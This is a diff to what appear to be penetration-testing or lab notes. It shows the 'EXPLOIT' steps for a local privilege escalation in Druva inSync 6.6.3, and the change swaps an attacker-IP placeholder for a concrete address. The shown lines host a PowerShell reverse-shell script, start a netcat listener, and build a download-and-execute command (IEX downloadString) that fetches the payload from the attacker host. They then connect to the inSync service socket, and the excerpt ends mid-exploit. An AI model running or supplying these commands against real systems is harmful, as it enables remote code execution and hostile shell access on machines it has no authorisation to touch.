@@ -104,14 +104,14 @@ Get-Process -Id <PID_from_netstat>
 ### EXPLOIT
 ```powershell
 # 1. Host payload on attack machine
-# shell.ps1: Invoke-PowerShellTcp -Reverse -IPAddress <ATTACKER_IP> -Port 4444
+# shell.ps1: Invoke-PowerShellTcp -Reverse -IPAddress 172.16.5.200 -Port 4444
 python3 -m http.server 8080
 
 # 2. Start listener
 nc -lvnp 4444
 
 # 3. Execute PoC on target (adapted for Druva inSync 6.6.3)
-$cmd = "powershell IEX(New-Object Net.Webclient).downloadString('http://<ATTACKER_IP>:8080/shell.ps1')"
+$cmd = "powershell IEX(New-Object Net.Webclient).downloadString('http://172.16.5.200:8080/shell.ps1')"
 
 $s = New-Object System.Net.Sockets.Socket([System.Net.Sockets.AddressFamily]::InterNetwork, [System.Net.Sockets.SocketType]::Stream, [System.Net.Sockets.ProtocolType]::Tcp)
 $s.Connect("127.0.0.1", 6064)
